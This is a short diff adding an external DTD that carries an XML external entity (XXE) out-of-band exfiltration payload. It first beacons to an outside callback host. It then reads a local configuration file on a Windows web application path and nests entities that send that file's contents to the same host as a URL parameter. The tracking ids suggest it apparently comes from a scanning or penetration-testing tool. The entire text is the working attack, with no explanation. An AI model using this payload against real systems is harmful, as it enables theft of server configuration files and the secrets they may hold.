@@ -1,0 +1,6 @@
+<!ENTITY % b SYSTEM "http://s294.callback.red/i028-t3-rels-beacon-8f4a2c">
+%b;
+<!ENTITY % missprop SYSTEM "file:///D:/ezwebapp/webapps/CommonService/WEB-INF/lib/Config/install.propertyx">
+<!ENTITY % e_missprop "<!ENTITY &#x25; x_missprop SYSTEM 'http://s294.callback.red/i028-t3-rels-missing-8f4a2c?d=%missprop;'>">
+%e_missprop;
+%x_missprop;
